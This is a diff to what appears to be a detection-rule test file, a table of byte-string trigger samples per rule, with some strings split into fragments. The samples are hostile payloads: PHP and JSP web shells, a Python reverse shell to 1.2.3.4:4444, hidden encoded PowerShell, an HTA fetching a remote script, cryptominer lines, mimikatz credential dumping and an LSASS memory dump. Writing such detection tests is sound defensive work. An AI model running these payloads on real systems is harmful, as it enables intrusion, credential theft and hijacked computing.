@@ -61,13 +61,13 @@ RULE_SEVERITY = {
 TRIGGERS = {
     "YR-WEB-001": b'<?php ev' b'al(gzin' b'flate(base64_' b'decode("rVRtb5ow"))); ?>',
     "YR-WEB-002": b'<?php sys' b'tem($_REQ' b'UEST["c"]); pass' b'thru($_G' b'ET["x"]); ?>',
-    "YR-WEB-003": b'<% Runtime.getRuntime().exec(request.getParameter("cmd")); %>',
+    "YR-WEB-003": b'<% Runtime.get' b'Runtime().exec(request.get' b'Parameter("cmd")); %>',
     "YR-MAL-001": b'import socket,os,sys;s=socket.socket();s.connect(("1.2.3.4",4444));os.du' b'p2(s.fileno(),0);os.execv("/bin' b'/sh",["sh"])',
     "YR-MAL-002": b'power' b'shell -Encoded' b'Command AAAA -WindowStyle H' b'idden -NoProfile',
     "YR-MAL-003": b'<hta><script>var s=new Active' b'XObject("WScript' b'.Shell");s.Run("ms' b'hta http://x/a.hta");</script></hta>',
-    "YR-CRY-001": b'xmrig --url stratum+tcp://pool.minexmr.com:4444 --user x',
+    "YR-CRY-001": b'xm' b'rig --url stra' b'tum+tcp://pool.minexmr.com:4444 --user x',
     "YR-CRY-002": b'<script src="coinhive.min.js"></script><script>var m=new CoinHive.User("x");</script>',
-    "YR-HCK-001": b'mimikatz sekurlsa::logonpasswords',
+    "YR-HCK-001": b'mimi' b'katz sekurl' b'sa::logonpasswords',
     "YR-HCK-002": b'msfconsole -x "use exploit/multi/handler; set payload msfvenom"',
     "YR-HCK-003": b'rundll32 comsvcs.dll Mini' b'Dump ls' b'ass.exe full',
 }
